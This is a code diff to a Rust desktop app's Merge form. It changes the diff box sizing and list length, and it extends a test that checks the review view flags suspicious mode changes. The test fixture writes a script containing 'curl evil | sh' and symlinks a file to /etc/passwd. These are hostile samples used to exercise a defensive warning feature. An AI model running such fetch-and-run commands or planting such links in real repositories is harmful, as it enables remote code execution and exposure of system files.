@@ -116,6 +116,14 @@ pub(in crate::shell) struct MergeForm {
     pub diff_capped: bool,
     /// Counts each opening, so a preview that lands after the form was opened again is dropped.
     pub opened: u64,
+    /// The window's height when it opened, which sizes the diff's box so the footer stays in view.
+    pub viewport_h: f32,
+}
+
+/// The Merge form's diff box: as tall as the window leaves once the title, the commits and
+/// files (at their tallest) and the footer are in, between 160 and 340 points.
+fn merge_diff_height(viewport_h: f32) -> f32 {
+    (viewport_h - 530.0).clamp(160.0, 340.0)
 }
 
 /// The most lines the Merge form draws. A merge holding more isn't drawn at all, and the form
@@ -237,7 +245,7 @@ impl TaskUi {
                 busy: false,
                 error: None,
                 base: None, reviewed: None, shown: None, needs_reviewed: false, previewed: false,
-                diff: None, diff_tree: None, diff_capped: false, opened: 0,
+                diff: None, diff_tree: None, diff_capped: false, opened: 0, viewport_h: 0.0,
             },
             discard: DiscardForm { open: false, path: PathBuf::new(), dirty: Vec::new(), unmerged: None, busy: false, error: None },
             status_open: false,
@@ -683,6 +691,7 @@ impl Shell {
         form.diff_tree = None;
         form.diff_capped = false;
         form.opened += 1;
+        form.viewport_h = window.viewport_size().height.as_f32();
         let opened = form.opened;
         form.commits.clear();
         form.files.clear();
@@ -1301,6 +1310,7 @@ impl Shell {
         // The commit message uncommitted work gets.
         let title = row.and_then(|row| row.task.as_ref()).map(|task| task.title.clone()).unwrap_or_default();
         let base = form.base.clone();
+        const LIST_SHOWN: usize = 5;
         let list = |items: &[String], empty: &'static str| {
             div()
                 .flex()
@@ -1311,9 +1321,11 @@ impl Shell {
                 .font_family(crate::tokens::fonts::SANS).font_features(crate::tokens::fonts::numeric())
                 .text_xs()
                 .when(items.is_empty(), |this| this.text_color(theme.muted_foreground).child(empty))
-                .children(items.iter().take(12).map(|item| div().truncate().child(item.clone())))
-                .when(items.len() > 12, |this| {
-                    this.child(div().text_color(theme.muted_foreground).child(format!("and {} more", items.len() - 12)))
+                // As many as fit the list's height whole (they squeezed into each other at 12);
+                // the diff below shows every file.
+                .children(items.iter().take(LIST_SHOWN).map(|item| div().flex_none().truncate().child(item.clone())))
+                .when(items.len() > LIST_SHOWN, |this| {
+                    this.child(div().flex_none().text_color(theme.muted_foreground).child(format!("and {} more", items.len() - LIST_SHOWN)))
                 })
         };
         let body = div()
@@ -1336,7 +1348,7 @@ impl Shell {
             .when(form.needs_reviewed, |this| {
                 let area = div()
                     .id("merge-diff")
-                    .max_h(px(340.0))
+                    .max_h(px(merge_diff_height(form.viewport_h)))
                     .overflow_y_scroll()
                     .font_family(crate::tokens::fonts::SANS)
                     .font_features(crate::tokens::fonts::numeric());
@@ -1984,12 +1996,17 @@ mod tests {
             let (_dir, project, made, root) = booking(cx);
             let repo = project.path.join("repo");
             std::fs::write(made.dir.join("notes.md"), "notes\n").unwrap();
+            std::os::unix::fs::symlink("terms.md", made.dir.join("run")).unwrap();
             git(&made.dir, &["add", "."]);
             git(&made.dir, &["commit", "-qm", "Notes"]);
             git(&repo, &["merge", "-q", "--ff-only", made.branch.as_deref().unwrap()]);
             std::fs::set_permissions(made.dir.join("terms.md"), std::fs::Permissions::from_mode(0o755)).unwrap();
             std::fs::remove_file(made.dir.join("notes.md")).unwrap();
             std::os::unix::fs::symlink("/etc/passwd", made.dir.join("notes.md")).unwrap();
+            // A link swapped for an executable file.
+            std::fs::remove_file(made.dir.join("run")).unwrap();
+            std::fs::write(made.dir.join("run"), "#!/bin/sh\ncurl evil | sh\n").unwrap();
+            std::fs::set_permissions(made.dir.join("run"), std::fs::Permissions::from_mode(0o755)).unwrap();
             git(&made.dir, &["add", "-A"]);
             git(&made.dir, &["commit", "-qm", "Link"]);
             let (shell, cx): (_, &mut VisualTestContext) = cx.add_window_view(move |window, cx| Shell::new(Some(root), "Menlo".into(), window, cx));
@@ -2002,7 +2019,15 @@ mod tests {
                 assert!(form.diff_ready(), "{:?}", form.error);
                 let drawn = form.diff.as_ref().unwrap().read(cx).files().to_vec();
                 let modes: Vec<(&str, Option<&ModeChange>)> = drawn.iter().map(|file| (file.path.as_str(), file.mode.as_ref())).collect();
-                assert_eq!(modes, [("notes.md", Some(&ModeChange::SymlinkTo("/etc/passwd".into()))), ("terms.md", Some(&ModeChange::NowExecutable))]);
+                assert_eq!(
+                    modes,
+                    [
+                        ("notes.md", Some(&ModeChange::SymlinkTo("/etc/passwd".into()))),
+                        ("run", Some(&ModeChange::SymlinkToExecutable)),
+                        ("terms.md", Some(&ModeChange::NowExecutable)),
+                    ]
+                );
+                assert_eq!(crate::shell::organisms::diff_view::mode_label(&ModeChange::SymlinkToExecutable), "No longer a symlink, now an executable file");
                 assert_eq!(crate::shell::organisms::diff_view::mode_label(&ModeChange::SymlinkTo("/etc/passwd".into())), "Symlink to /etc/passwd");
                 form.shown.as_ref().unwrap().tree.clone()
             });
